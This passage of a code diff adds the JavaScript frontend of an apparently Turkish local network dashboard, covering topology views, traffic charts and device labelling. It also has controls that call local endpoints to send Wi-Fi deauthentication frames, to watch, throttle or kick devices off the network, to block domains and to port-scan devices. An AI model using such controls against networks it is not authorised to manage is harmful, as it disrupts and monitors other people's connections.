+async function deleteVuln(id) {
+  try {
+    const r = await fetch("/api/vulns", {
+      method: "POST",
+      headers: {"Content-Type": "application/json"},
+      body: JSON.stringify({action: "delete", id})
+    });
+    const res = await r.json();
+    showToast(res.msg, res.ok ? "ok" : "err");
+    update();
+  } catch (e) {}
+}
+
+async function sendDeauth(mac) {
+  try {
+    const r = await fetch("/api/deauth", {
+      method: "POST",
+      headers: {"Content-Type": "application/json"},
+      body: JSON.stringify({mac})
+    });
+    const res = await r.json();
+    showToast(res.msg, res.ok ? "ok" : "err");
+  } catch (e) {
+    showToast("Hata: " + e.message, "err");
+  }
+}
+
+const COMMON_DEVICE_TYPES = [
+  "Modem / Gateway", "Bu Bilgisayar (Admin)", "Windows PC", "Mac / MacBook",
+  "iPhone / iPad", "Android Telefon", "Android Tablet", "Akıllı TV",
+  "Yazıcı", "IP Kamera", "Oyun Konsolu", "Akıllı Ev Cihazı (IoT)",
+  "Router / Access Point", "NAS / Sunucu", "Bilinmiyor"
+];
+
+async function editDeviceType(mac, currentType) {
+  const list = COMMON_DEVICE_TYPES.map((t, i) => `${i + 1}. ${t}`).join("\n");
+  const pick = prompt(
+    `Cihaz türünü seçin (numara yazın) veya kendi metninizi girin:\n${list}\n\nMevcut: ${currentType || "-"}`,
+    currentType || ""
+  );
+  if (pick === null) return;
+  const trimmed = pick.trim();
+  const idx = parseInt(trimmed, 10);
+  const finalType = (!isNaN(idx) && idx >= 1 && idx <= COMMON_DEVICE_TYPES.length)
+    ? COMMON_DEVICE_TYPES[idx - 1] : trimmed;
+  try {
+    await fetch("/api/device_type", {
+      method: "POST",
+      headers: {"Content-Type": "application/json"},
+      body: JSON.stringify({mac, device_type: finalType})
+    });
+    update();
+  } catch (e) {}
+}
+
+async function editDeviceAlias(mac, currentAlias) {
+  const name = prompt("Bu cihaz için kalıcı bir isim girin (boş bırakırsanız silinir):", currentAlias || "");
+  if (name === null) return;
+  try {
+    await fetch("/api/device_alias", {
+      method: "POST",
+      headers: {"Content-Type": "application/json"},
+      body: JSON.stringify({mac, alias: name})
+    });
+    update();
+  } catch (e) {}
+}
+
+async function sendWol(mac) {
+  try {
+    const r = await fetch("/api/wol", {
+      method: "POST",
+      headers: {"Content-Type": "application/json"},
+      body: JSON.stringify({mac})
+    });
+    const res = await r.json();
+    showToast(res.msg, res.ok ? "ok" : "err");
+  } catch (e) {}
+}
+
+function scanDevicePorts(ip, mac) {
+  openDeviceFocus(ip, mac, false);
+  runDeepScan();
+}
+
+function openDeviceFocus(ip, mac, autoWatch = false) {
+  focusIp = ip;
+  switchTab("focus");
+  if (autoWatch && appData && appData.has_scapy) {
+    const d = appData.devices.find(x => x.ip === ip);
+    if (d && d.control_mode !== "watch" && ip !== appData.own_ip && ip !== appData.gateway) {
+      setDeviceMode(ip, mac, "watch", false);
+    }
+  }
+  renderFocusPanel();
+}
+
+async function setDeviceMode(ip, mac, mode, doRefresh = true) {
+  try {
+    const r = await fetch("/api/device_mode", {
+      method: "POST",
+      headers: {"Content-Type": "application/json"},
+      body: JSON.stringify({ip, mac, mode})
+    });
+    const res = await r.json();
+    if (!res.ok) showToast("Uyarı: " + res.msg, "err");
+    else if (doRefresh) update();
+  } catch (e) {
+    showToast("İstek hatası: " + e.message, "err");
+  }
+}
+
+async function addBlockedDomain() {
+  if (!focusIp) return;
+  const inp = $("blockDomainInput");
+  const domain = inp.value.trim();
+  if (!domain) return;
+  await toggleDomainBlock(focusIp, domain, "add");
+  inp.value = "";
+}
+
+async function toggleDomainBlock(ip, domain, action) {
+  try {
+    const r = await fetch("/api/domain_block", {
+      method: "POST",
+      headers: {"Content-Type": "application/json"},
+      body: JSON.stringify({ip, domain, action})
+    });
+    const res = await r.json();
+    if (!res.ok) alert("Hata: " + res.msg);
+    else update();
+  } catch (e) {
+    showToast("İstek hatası: " + e.message, "err");
+  }
+}
+
+function drawChart(id, series, maxPoints = 300, leftLabel = "5 dk önce") {
+  const c = $(id);
+  if (!c || !c.clientWidth) return;
+  const w = c.clientWidth, h = c.clientHeight, dpr = window.devicePixelRatio || 1;
+  c.width = w * dpr; c.height = h * dpr;
+  const ctx = c.getContext("2d");
+  ctx.setTransform(dpr, 0, 0, dpr, 0, 0);
+  ctx.clearRect(0, 0, w, h);
+
+  let max = 0;
+  series.forEach(s => s.data.forEach(v => { if (v != null && v > max) max = v; }));
+  max = max <= 0 ? 1 : max * 1.15;
+
+  const L = 48, T = 10, B = 20, pw = w - L - 10, ph = h - T - B;
+  ctx.font = "11px Inter, sans-serif";
+  ctx.fillStyle = "#64748b";
+  ctx.strokeStyle = "#1b263b";
+  ctx.lineWidth = 1;
+
+  for (let i = 0; i <= 4; i++) {
+    const y = T + ph * i / 4;
+    ctx.beginPath(); ctx.moveTo(L, y); ctx.lineTo(w - 10, y); ctx.stroke();
+    ctx.fillText((max * (1 - i / 4)).toFixed(max < 10 ? 1 : 0), 4, y + 4);
+  }
+  ctx.fillText(leftLabel, L, h - 4);
+  ctx.fillText("şimdi", w - 38, h - 4);
+
+  series.forEach(s => {
+    ctx.strokeStyle = s.color;
+    ctx.lineWidth = 2.2;
+    ctx.beginPath();
+    let pen = false;
+    const n = s.data.length;
+    s.data.forEach((v, i) => {
+      if (v == null) { pen = false; return; }
+      const px = L + pw * (maxPoints - n + i) / Math.max(1, maxPoints - 1);
+      const py = T + ph * (1 - v / max);
+      if (!pen) { ctx.moveTo(px, py); pen = true; }
+      else ctx.lineTo(px, py);
+    });
+    ctx.stroke();
+  });
+}
+
+function escHtml(s) {
+  return String(s == null ? "" : s)
+    .replace(/&/g, "&amp;")
+    .replace(/</g, "&lt;")
+    .replace(/>/g, "&gt;")
+    .replace(/"/g, "&quot;")
+    .replace(/'/g, "&#39;");
+}
+
+const TOPO_PAGE_SIZE = 60;
+
+const topoState = {
+  layout: "cluster",       // "cluster" (Canlı Sinir Ağı) | "tree" | "matrix"
+  focusedGroup: null,      // null = Tüm Ağ, string = kategori odak
+  page: 0,
+  sim500: false,
+  simDevices: null,
+  zoom: 1,
+  panX: 0,
+  panY: 0,
+  dragging: false,
+  dragMoved: false,
+  dragStartX: 0,
+  dragStartY: 0,
+  hoveredId: null,
+  selectedIp: null,
+  lastInspectorSig: "",
+  lastMatrixSig: "",
+  lastGraphSig: "",
+  collapsedMatrixGroups: new Set(),
+  nodes: [],
+  edges: [],
+  pulses: [],
+  animId: null,
+  bound: false,
+  autoFitted: false
+};
+
+function generateSim500Devices() {
+  if (topoState.simDevices) return topoState.simDevices;
+  const devs = [];
+  const specs = [
+    {cat: "Mobil Cihazlar", count: 260, types: ["iPhone / iPad", "Android Telefon", "Samsung Telefon"], vendors: ["Apple Inc.", "Samsung Electronics", "Xiaomi Communications", "Bilinmiyor"], prefix: "Mobile"},
+    {cat: "Bilgisayarlar", count: 120, types: ["Windows Bilgisayar", "MacBook", "Dizüstü PC"], vendors: ["Intel Corporate", "Apple Inc.", "Dell Inc.", "Lenovo"], prefix: "DESKTOP"},
+    {cat: "Ağ & AP", count: 35, types: ["Ruijie Ağ Cihazı", "TP-Link (Router/IoT)", "Ağ Cihazı"], vendors: ["Ruijie Networks", "TP-Link", "Zyxel Communications"], prefix: "RAP"},
+    {cat: "Diğer / IoT", count: 78, types: ["IP Kamera", "Akıllı TV", "Yazıcı", "IoT Cihaz (ESP)"], vendors: ["Hikvision", "LG Electronics", "HP Inc.", "Espressif Inc."], prefix: "IOT"},
+    {cat: "Sahte Wi-Fi", count: 6, types: ["iPhone / iPad", "Android Telefon"], vendors: ["Bilinmiyor"], prefix: "RogueClient", rogue: true}
+  ];
+  const ownIp = (appData && appData.own_ip) || "192.168.1.184";
+  devs.push({
+    ip: ownIp, mac: "9C-2F-9D-6E-CC-81", alias: "", vendor: "Intel Corporate",
+    hostname: "Admin-PC", device_type: "Bu Bilgisayar (Admin)", display_name: "Admin-PC",
+    ports: [135, 139, 445], ping_ms: 0.0, active: true, is_rogue_client: false,
+    control_mode: "normal", rx_bytes: 48200000, tx_bytes: 12400000,
+    down_kbps: 420.5, up_kbps: 85.2, current_app: "GitHub (github.com)"
+  });
+
+  let seq = 1;
+  specs.forEach(sp => {
+    for (let i = 0; i < sp.count; i++) {
+      const sub = sp.rogue ? 137 : (1 + Math.floor(seq / 250));
+      const host = sp.rogue ? (10 + i) : (2 + (seq % 250));
+      const ip = `192.168.${sub}.${host}`;
+      seq++;
+      const active = (seq % 5 !== 0);
+      let mode = "normal";
+      if (seq % 67 === 0) mode = "block";
+      else if (seq % 43 === 0) mode = "watch";
+      else if (seq % 59 === 0) mode = "throttle";
+      const dtype = sp.types[i % sp.types.length];
+      const vendor = sp.vendors[i % sp.vendors.length];
+      const name = `${sp.prefix}-${String(i + 1).padStart(3, "0")}`;
+      const dk = active ? Number(((seq * 37) % 850).toFixed(1)) : 0;
+      const uk = active ? Number(((seq * 13) % 180).toFixed(1)) : 0;
+      devs.push({
+        ip,
+        mac: `AA-BB-${String(sub).padStart(2,"0")}-${String(host % 99).padStart(2,"0")}-${String((seq*7)%99).padStart(2,"0")}-${String((seq*11)%99).padStart(2,"0")}`,
+        alias: "", vendor, hostname: name, device_type: dtype, display_name: name,
+        ports: (seq % 4 === 0) ? [80, 443] : (seq % 3 === 0 ? [62078] : []),
+        ping_ms: active ? (2 + (seq % 48)) : null,
+        active, is_rogue_client: Boolean(sp.rogue),
+        control_mode: mode,
+        rx_bytes: active ? (seq * 185000) : 0,
+        tx_bytes: active ? (seq * 42000) : 0,
+        down_kbps: dk, up_kbps: uk,
+        current_app: active ? (["YouTube (youtube.com)", "Instagram (instagram.com)", "WhatsApp (whatsapp.com)", "Google (google.com)", "-"][seq % 5]) : "-"
+      });
+    }
+  });
+  topoState.simDevices = devs;
+  return devs;
+}
+
+function getTopoDevicesSource() {
+  if (topoState.sim500) return generateSim500Devices();
+  return appData ? appData.devices : [];
+}
+
+function toggleTopoSim500() {
+  topoState.sim500 = !topoState.sim500;
+  topoState.focusedGroup = null;
+  topoState.page = 0;
+  topoState.selectedIp = null;
+  topoState.autoFitted = false;
+  topoState.lastMatrixSig = "";
+  topoState.lastInspectorSig = "";
+  topoState.lastGraphSig = "";
+  $("topoSimBtn").classList.toggle("active", topoState.sim500);
+  $("topoSimBanner").style.display = topoState.sim500 ? "flex" : "none";
+  drawTopology();
+}
+
+function getTopoCategory(d) {
+  const ownIp = appData ? appData.own_ip : "";
+  if (d.ip === ownIp) return "Yönetici (Bu PC)";
+  if (d.is_rogue_client) return "Sahte Wi-Fi";
+  const s = `${d.device_type || ""} ${d.vendor || ""} ${d.hostname || ""}`.toLowerCase();
+  if (/iphone|ipad|android|mobil|telefon|tablet|galaxy|redmi|xiaomi|huawei|oppo|vivo/.test(s)) return "Mobil Cihazlar";
+  if (/pc|bilgisayar|windows|macbook|mac|desktop|laptop|intel|realtek/.test(s)) return "Bilgisayarlar";
+  if (/modem|router|access point|ağ cihazı|ruijie|zyxel|tp-link|ubiquiti|mikrotik|^rap\d/.test(s)) return "Ağ & AP";
+  return "Diğer / IoT";
+}
+
+function setTopoLayout(mode) {
+  topoState.layout = mode;
+  $("topoModeCluster").classList.toggle("active", mode === "cluster");
+  $("topoModeTree").classList.toggle("active", mode === "tree");
+  $("topoModeMatrix").classList.toggle("active", mode === "matrix");
+
+  const isMatrix = mode === "matrix";
+  $("topologyCanvas").style.display = isMatrix ? "none" : "block";
+  $("topoZoomBar").style.display = isMatrix ? "none" : "flex";
+  $("topoLabelToggleWrap").style.display = isMatrix ? "none" : "flex";
+  $("topoMatrix").classList.toggle("active", isMatrix);
+  $("topoTooltip").style.display = "none";
+
+  topoState.autoFitted = false;
+  topoState.lastMatrixSig = "";
+  topoState.lastGraphSig = "";
+  drawTopology();
+}
+
+function setTopoFocusedGroup(groupName) {
+  topoState.focusedGroup = groupName;
+  topoState.page = 0;
+  topoState.autoFitted = false;
+  topoState.lastGraphSig = "";
+  drawTopology();
+}
+
+function setTopoPage(p) {
+  topoState.page = Math.max(0, p);
+  topoState.autoFitted = false;
+  topoState.lastGraphSig = "";
+  drawTopology();
+}
+
+function onTopoFilterChange() {
+  topoState.page = 0;
+  topoState.autoFitted = false;
+  topoState.lastMatrixSig = "";
+  topoState.lastGraphSig = "";
+  drawTopology();
+}
+
+function zoomTopo(factor) {
+  topoState.zoom = Math.max(0.18, Math.min(4.2, topoState.zoom * factor));
+  renderTopologyFrame();
+}
+
+function resetTopoView() {
+  const c = $("topologyCanvas");
+  if (!c || !topoState.nodes.length) {
+    topoState.zoom = 1; topoState.panX = 0; topoState.panY = 0;
+    return renderTopologyFrame();
+  }
+  let minX = Infinity, maxX = -Infinity, minY = Infinity, maxY = -Infinity;
+  topoState.nodes.forEach(n => {
+    const pad = n.kind === "group" ? 68 : 34;
+    minX = Math.min(minX, n.x - pad); maxX = Math.max(maxX, n.x + pad);
+    minY = Math.min(minY, n.y - pad); maxY = Math.max(maxY, n.y + pad);
+  });
+  const bw = Math.max(200, maxX - minX), bh = Math.max(200, maxY - minY);
+  const w = c.clientWidth || 800, h = c.clientHeight || 590;
+  topoState.zoom = Math.max(0.22, Math.min(1.25, Math.min((w - 64) / bw, (h - 82) / bh)));
+  topoState.panX = -((minX + maxX) / 2) * topoState.zoom;
+  topoState.panY = -((minY + maxY) / 2) * topoState.zoom + 12;
+  topoState.autoFitted = true;
+  renderTopologyFrame();
+}
+
+function bindTopoEvents() {
+  if (topoState.bound) return;
+  topoState.bound = true;
+  const c = $("topologyCanvas");
+  const tip = $("topoTooltip");
+
+  const toWorld = (e) => {
+    const r = c.getBoundingClientRect();
+    const sx = e.clientX - r.left, sy = e.clientY - r.top;
+    return {
+      sx, sy,
+      wx: (sx - c.clientWidth / 2 - topoState.panX) / topoState.zoom,
+      wy: (sy - c.clientHeight / 2 - topoState.panY) / topoState.zoom
+    };
+  };
+
+  const hitTest = (wx, wy) => {
+    const minHit = 10 / Math.max(0.35, topoState.zoom);
+    for (let i = topoState.nodes.length - 1; i >= 0; i--) {
+      const n = topoState.nodes[i];
+      const hr = Math.max(n.r + 4, minHit);
+      const dx = wx - n.x, dy = wy - n.y;
+      if (dx * dx + dy * dy <= hr * hr) return n;
+    }
+    return null;
+  };
+
+  c.addEventListener("wheel", (e) => {
+    e.preventDefault();
+    const {sx, sy} = toWorld(e);
+    const factor = e.deltaY < 0 ? 1.16 : 0.86;
+    const nextZoom = Math.max(0.18, Math.min(4.2, topoState.zoom * factor));
+    const ratio = nextZoom / topoState.zoom;
+    topoState.panX = sx - c.clientWidth / 2 - (sx - c.clientWidth / 2 - topoState.panX) * ratio;
+    topoState.panY = sy - c.clientHeight / 2 - (sy - c.clientHeight / 2 - topoState.panY) * ratio;
+    topoState.zoom = nextZoom;
+    renderTopologyFrame();
+  }, {passive: false});
+
+  c.addEventListener("mousedown", (e) => {
+    if (e.button !== 0) return;
+    topoState.dragging = true;
+    topoState.dragMoved = false;
+    topoState.dragStartX = e.clientX - topoState.panX;
+    topoState.dragStartY = e.clientY - topoState.panY;
+    c.classList.add("grabbing");
+  });
+
+  window.addEventListener("mousemove", (e) => {
+    if (topoState.dragging) {
+      const nx = e.clientX - topoState.dragStartX;
+      const ny = e.clientY - topoState.dragStartY;
+      if (Math.hypot(nx - topoState.panX, ny - topoState.panY) > 4) topoState.dragMoved = true;
+      topoState.panX = nx;
+      topoState.panY = ny;
+      tip.style.display = "none";
+      renderTopologyFrame();
+      return;
+    }
+    if (!$("tab-topology").classList.contains("active") || topoState.layout === "matrix") return;
+    const r = c.getBoundingClientRect();
+    if (e.clientX < r.left || e.clientX > r.right || e.clientY < r.top || e.clientY > r.bottom) {
+      if (topoState.hoveredId) {
+        topoState.hoveredId = null;
+        tip.style.display = "none";
+        renderTopologyFrame();
+      }
+      return;
+    }
+    const {sx, sy, wx, wy} = toWorld(e);
+    const hit = hitTest(wx, wy);
+    const newId = hit ? hit.id : null;
+    c.style.cursor = hit ? "pointer" : "grab";
+    if (hit) {
+      tip.style.display = "block";
+      tip.style.left = Math.max(10, Math.min(c.clientWidth - 250, sx + 14)) + "px";
+      tip.style.top = Math.max(10, Math.min(c.clientHeight - 105, sy - 10)) + "px";
+      if (hit.kind === "device") {
+        const d = hit.dev;
+        tip.innerHTML = `<div style="font-weight:700;color:var(--text)">${escHtml(d.display_name)}</div>
+          <div class="mono c-cyan">${escHtml(d.ip)}</div>
+          <div style="color:var(--muted);margin-top:2px">${escHtml(d.device_type)} · ${d.ping_ms != null ? d.ping_ms + " ms" : "Pasif"}</div>
+          <div style="color:var(--green);font-size:10.5px;margin-top:2px">↓${d.down_kbps} / ↑${d.up_kbps} Kbps</div>`;
+      } else if (hit.kind === "group") {
+        tip.innerHTML = `<div style="font-weight:700;color:var(--cyan)">${escHtml(hit.label)}</div>
+          <div style="color:var(--text);margin-top:2px">${hit.count} cihaz (${hit.activeCount} aktif)</div>
+          <div style="color:var(--muted);font-size:10.5px;margin-top:3px">Sadece bu gruba odaklanmak için tıkla</div>`;
+      } else {
+        tip.innerHTML = `<div style="font-weight:700;color:var(--cyan)">Modem / Gateway</div>
+          <div class="mono">${escHtml(hit.sub)}</div>
+          <div style="color:var(--muted);font-size:10.5px;margin-top:2px">Tüm ağı görmek için tıkla</div>`;
+      }
+    } else {
+      tip.style.display = "none";
+    }
+    if (newId !== topoState.hoveredId) {
+      topoState.hoveredId = newId;
+      renderTopologyFrame();
+    }
+  });
+
+  window.addEventListener("mouseup", () => {
+    if (!topoState.dragging) return;
+    topoState.dragging = false;
+    c.classList.remove("grabbing");
+  });
+
+  c.addEventListener("click", (e) => {
+    if (topoState.dragMoved) return;
+    const {wx, wy} = toWorld(e);
+    const hit = hitTest(wx, wy);
+    if (!hit) {
+      topoState.selectedIp = null;
+      topoState.lastInspectorSig = "";
+      renderTopoInspector(true);
+      renderTopologyFrame();
+      return;
+    }
+    if (hit.kind === "group") {
+      setTopoFocusedGroup(topoState.focusedGroup === hit.groupKey ? null : hit.groupKey);
+    } else if (hit.kind === "device") {
+      topoState.selectedIp = hit.dev.ip;
+      renderTopoInspector(true);
+      renderTopologyFrame();
+    } else if (hit.kind === "gateway") {
+      if (topoState.focusedGroup) {
+        setTopoFocusedGroup(null);
+      } else {
+        topoState.selectedIp = (appData && appData.gateway) || "__gateway__";
+        renderTopoInspector(true);
+        renderTopologyFrame();
+      }
+    }
+  });
+
+  $("topoSearch").addEventListener("input", () => {
+    topoState.page = 0;
+    topoState.lastMatrixSig = "";
+    topoState.lastGraphSig = "";
+    drawTopology();
+  });
+}
+
+function renderTopoInspector(force = false) {
+  const box = $("topoInspector");
+  if (!box || !appData) return;
+
+  const source = getTopoDevicesSource();
+
+  if (!topoState.selectedIp) {
+    if (force || topoState.lastInspectorSig !== "empty") {
+      topoState.lastInspectorSig = "empty";
+      box.innerHTML = `<div class="empty-state" style="padding:44px 12px">
+        <div class="es-icon">🧠</div>
+        Detaylarını görmek ve doğrudan müdahale etmek için sinir ağından bir düğüme tıklayın.
+      </div>`;
+    }
+    return;
+  }
+
+  const d = source.find(x => x.ip === topoState.selectedIp);
+  if (!d) {
+    if (topoState.selectedIp === appData.gateway || topoState.selectedIp === "__gateway__") {
+      const gw = appData.ping.gateway || {};
+      const activeCount = source.filter(x => x.active).length;
+      const sig = `gw|${appData.gateway}|${gw.last}|${activeCount}|${source.length}`;
+      if (!force && sig === topoState.lastInspectorSig) return;
+      topoState.lastInspectorSig = sig;
+      box.innerHTML = `
+        <div style="display:flex;justify-content:space-between;align-items:flex-start;gap:8px">
+          <div>
+            <div style="font-size:15px;font-weight:700">Modem / Gateway</div>
+            <div style="font-size:11.5px;color:var(--muted)">Yerel Ağ Merkezi</div>
+          </div>
+          <span class="tag tag-on">Merkez</span>
+        </div>
+        <div>
+          <div class="topo-kv"><span>Gateway IP</span><span class="mono c-cyan">${escHtml(appData.gateway || "-")}</span></div>
+          <div class="topo-kv"><span>Alt Ağ</span><span class="mono">${escHtml(appData.network)}</span></div>
+          <div class="topo-kv"><span>Arayüz</span><span class="mono">${escHtml(appData.iface)}</span></div>
+          <div class="topo-kv"><span>Modem Ping</span><span class="mono ${msCls(gw.last)}">${gw.last != null ? gw.last.toFixed(0) + " ms" : "-"}</span></div>
+          <div class="topo-kv"><span>Aktif / Kayıtlı</span><span class="mono">${activeCount} / ${source.length}</span></div>
+        </div>
+      `;
+    }
+    return;
+  }
+
+  const sig = [
+    topoState.sim500, d.ip, d.display_name, d.device_type, d.control_mode, d.active,
+    d.ping_ms, d.down_kbps, d.up_kbps, d.rx_bytes, d.tx_bytes,
+    d.current_app, (d.ports || []).join(","), appData.has_scapy
+  ].join("|");
+  if (!force && sig === topoState.lastInspectorSig) return;
+  topoState.lastInspectorSig = sig;
+
+  const statusTag = d.control_mode === "block" ? '<span class="tag tag-blk">Ağdan Atıldı</span>'
+    : d.control_mode === "throttle" ? '<span class="tag tag-rogue">Hız Kısıtlı</span>'
+    : d.control_mode === "watch" ? '<span class="tag tag-watch">İzlemede</span>'
+    : d.active ? '<span class="tag tag-on">Aktif</span>'
+    : '<span class="tag tag-off">Pasif</span>';
+
+  box.innerHTML = `
+    <div style="display:flex;justify-content:space-between;align-items:flex-start;gap:8px">
+      <div>
+        <div style="font-size:15px;font-weight:700">${escHtml(d.display_name)}</div>
+        <div style="font-size:11.5px;color:var(--muted)">${escHtml(d.device_type)}</div>
+      </div>
+      ${statusTag}
+    </div>
+    <div>
+      <div class="topo-kv"><span>IP Adresi</span><span class="mono c-cyan">${escHtml(d.ip)}</span></div>
+      <div class="topo-kv"><span>MAC Adresi</span><span class="mono">${escHtml(d.mac)}</span></div>
+      <div class="topo-kv"><span>Üretici</span><span>${escHtml(d.vendor)}</span></div>
+      <div class="topo-kv"><span>Gecikme (Ping)</span><span class="mono ${d.ping_ms != null ? msCls(d.ping_ms) : ""}">${d.ping_ms != null ? d.ping_ms + " ms" : "-"}</span></div>
+      <div class="topo-kv"><span>Anlık Hız</span><span class="mono"><span class="c-green">↓${d.down_kbps}</span> / <span class="c-cyan">↑${d.up_kbps}</span> Kbps</span></div>
+      <div class="topo-kv"><span>Toplam Veri</span><span class="mono">${fmtB((d.rx_bytes || 0) + (d.tx_bytes || 0))}</span></div>
+      <div class="topo-kv"><span>Son Site</span><span style="color:var(--green)">${escHtml(d.current_app || "-")}</span></div>
+    </div>
+    <div>
+      <div style="font-size:11px;color:var(--muted);margin-bottom:5px">Açık Portlar</div>
+      <div>${(d.ports && d.ports.length) ? d.ports.map(p => `<span class="port-badge">${p}</span>`).join("") : '<span style="color:var(--dim);font-size:11.5px">Tespit edilmedi</span>'}</div>
+    </div>
+    <div class="topo-actions-grid" id="topoActionBtns"></div>
+  `;
+
+  const act = $("topoActionBtns");
+  if (topoState.sim500) {
+    act.innerHTML = '<div style="grid-column:1/-1;font-size:11px;color:var(--amber);text-align:center;padding:6px;background:rgba(251,191,36,0.08);border-radius:7px">Önizleme modunda aksiyonlar pasiftir.</div>';
+    return;
+  }
+
+  const mkBtn = (cls, text, onClick, disabled = false, fullSpan = false) => {
+    const b = document.createElement("button");
+    b.className = "btn " + cls;
+    b.innerHTML = text;
+    b.disabled = disabled;
+    if (fullSpan) b.style.gridColumn = "1 / -1";
+    b.onclick = onClick;
+    act.appendChild(b);
+  };
+
+  mkBtn("btn-watch", `${UI_ICONS.target} Odak Panelini Aç`, () => openDeviceFocus(d.ip, d.mac, false), false, true);
+  mkBtn("btn-ghost", `${UI_ICONS.search} Derin Tara`, () => scanDevicePorts(d.ip, d.mac));
+  mkBtn("btn-ghost", `${UI_ICONS.edit} İsim`, () => editDeviceAlias(d.mac, d.alias || ""));
+  mkBtn("btn-ghost", `${UI_ICONS.tag} Tür`, () => editDeviceType(d.mac, d.device_type || ""));
+
+  if (d.ip !== appData.own_ip && d.ip !== appData.gateway) {
+    mkBtn(
+      "btn-watch" + (d.control_mode === "watch" ? " active" : ""),
+      d.control_mode === "watch" ? `${UI_ICONS.stop} Durdur` : `${UI_ICONS.eye} İzle`,
+      () => setDeviceMode(d.ip, d.mac, d.control_mode === "watch" ? "normal" : "watch"),
+      !appData.has_scapy
+    );
+    mkBtn(
+      "btn-amber" + (d.control_mode === "throttle" ? " active" : ""),
+      d.control_mode === "throttle" ? `${UI_ICONS.check} Normal` : `${UI_ICONS.gauge} Yavaşlat`,
+      () => setDeviceMode(d.ip, d.mac, d.control_mode === "throttle" ? "normal" : "throttle"),
+      !appData.has_scapy
+    );
+    mkBtn(
+      "btn-block" + (d.control_mode === "block" ? " active" : ""),
+      d.control_mode === "block" ? `${UI_ICONS.check} Geri Al` : `${UI_ICONS.ban} Ağdan At`,
+      () => setDeviceMode(d.ip, d.mac, d.control_mode === "block" ? "normal" : "block"),
+      !appData.has_scapy
+    );
+    if (!d.active) {
+      mkBtn("btn-ghost", `${UI_ICONS.zap} Uyandır (WoL)`, () => sendWol(d.mac), false, true);
+    }
+  }
+}
+
+function renderTopoBreadcrumb(groups, totalPages, totalInGroup) {
+  const bc = $("topoBreadcrumb");
+  if (!bc) return;
+  let html = `<button class="topo-crumb ${!topoState.focusedGroup ? "active" : ""}" onclick="setTopoFocusedGroup(null)">🌐 Tüm Ağ (${groups.reduce((a, [,arr]) => a + arr.length, 0)})</button>`;
+  if (topoState.focusedGroup) {
+    html += `<span style="color:var(--dim)">›</span>
+      <span class="topo-crumb active">${escHtml(topoState.focusedGroup)} (${totalInGroup})</span>`;
+  } else if (topoState.layout !== "matrix") {
+    groups.forEach(([cat, arr]) => {
+      html += `<button class="topo-crumb" onclick="setTopoFocusedGroup('${escHtml(cat)}')">${escHtml(cat)} <span class="c-cyan">${arr.length}</span></button>`;
+    });
+  }
+  if (topoState.focusedGroup && totalPages > 1 && topoState.layout !== "matrix") {
+    html += `<div class="topo-pager">
+      <button ${topoState.page <= 0 ? "disabled" : ""} onclick="setTopoPage(${topoState.page - 1})">‹ Önceki</button>
+      <span>Sayfa <b>${topoState.page + 1}</b> / ${totalPages}</span>
+      <button ${topoState.page >= totalPages - 1 ? "disabled" : ""} onclick="setTopoPage(${topoState.page + 1})">Sonraki ›</button>
+    </div>`;
+  }
+  bc.innerHTML = html;
+}
+
+function renderTopoMatrix(groups, q) {
+  const box = $("topoMatrix");
+  if (!box) return;
+  const sig = [
+    topoState.sim500, q, topoState.selectedIp,
+    [...topoState.collapsedMatrixGroups].join(","),
+    groups.map(([cat, arr]) => cat + ":" + arr.map(d => d.ip + d.control_mode + (d.active ? 1 : 0)).join("")).join("|")
+  ].join("##");
+  if (sig === topoState.lastMatrixSig) return;
+  topoState.lastMatrixSig = sig;
+
+  const ownIp = appData ? appData.own_ip : "";
+  const matches = (d) => !q || [d.ip, d.mac, d.display_name, d.vendor, d.device_type].join(" ").toLowerCase().includes(q);
+
+  if (!groups.length) {
+    box.innerHTML = '<div class="empty-state"><div class="es-icon">🔎</div>Gösterilecek cihaz bulunamadı.</div>';
+    return;
+  }
+
+  box.innerHTML = groups.map(([cat, arr]) => {
+    const collapsed = topoState.collapsedMatrixGroups.has(cat);
+    const activeCnt = arr.filter(d => d.active).length;
+    const tiles = collapsed ? "" : `<div class="tm-grid">${arr.map(d => {
+      const hit = matches(d);
+      const stCls = d.control_mode === "block" ? "st-block"
+        : d.control_mode === "watch" ? "st-watch"
+        : d.control_mode === "throttle" ? "st-throttle"
+        : d.ip === ownIp ? "st-own"
+        : d.active ? "st-active" : "st-passive";
+      const selCls = topoState.selectedIp === d.ip ? " selected" : "";
+      const dimCls = (q && !hit) ? " dimmed" : "";
+      const oct = "." + d.ip.split(".").pop();
+      return `<div class="tm-tile ${stCls}${selCls}${dimCls}" data-ip="${escHtml(d.ip)}" title="${escHtml(d.display_name)} (${escHtml(d.ip)})">
+        <div class="tm-oct">${escHtml(oct)}</div>
+        <div class="tm-sub">${escHtml(d.display_name.slice(0, 9))}</div>
+      </div>`;
+    }).join("")}</div>`;
+
+    return `<div class="tm-group">
+      <div class="tm-group-head" data-cat="${escHtml(cat)}">
+        <div class="tm-group-title">${collapsed ? "▸" : "▾"} ${escHtml(cat)}</div>
+        <div class="tm-group-meta">${activeCnt} aktif / ${arr.length} cihaz</div>
+      </div>
+      ${tiles}
+    </div>`;
+  }).join("");
+
+  box.querySelectorAll(".tm-group-head").forEach(el => {
+    el.onclick = () => {
+      const cat = el.dataset.cat;
+      if (topoState.collapsedMatrixGroups.has(cat)) topoState.collapsedMatrixGroups.delete(cat);
+      else topoState.collapsedMatrixGroups.add(cat);
+      topoState.lastMatrixSig = "";
+      renderTopoMatrix(groups, q);
+    };
+  });
+
+  box.querySelectorAll(".tm-tile").forEach(el => {
+    el.onclick = () => {
+      topoState.selectedIp = el.dataset.ip;
+      topoState.lastMatrixSig = "";
+      renderTopoInspector(true);
+      renderTopoMatrix(groups, q);
+    };
+  });
+}
+
+function getEdgeStyle(d, q, hit, dense = false) {
+  const traffic = (d.down_kbps || 0) + (d.up_kbps || 0);
+  const w = d.control_mode !== "normal" ? 2.0
+    : traffic > 250 ? 1.8
+    : dense ? 0.75 : 1.05;
+  const alphaActive = dense ? 0.24 : 0.36;
+  return {
+    color: d.control_mode === "block" ? "#fb7185"
+         : d.control_mode === "watch" ? "#818cf8"
+         : d.control_mode === "throttle" ? "#fbbf24"
+         : d.is_rogue_client ? "rgba(251,191,36,0.52)"
+         : d.active ? `rgba(52,211,153,${alphaActive})` : "rgba(100,116,139,0.16)",
+    width: w,
+    dashed: d.control_mode === "block",
+    dim: Boolean(q && !hit),
+    traffic
+  };
+}
+
+function makeQuadControl(x1, y1, x2, y2, bend) {
+  const mx = (x1 + x2) / 2, my = (y1 + y2) / 2;
+  const dx = x2 - x1, dy = y2 - y1;
+  const len = Math.hypot(dx, dy) || 1;
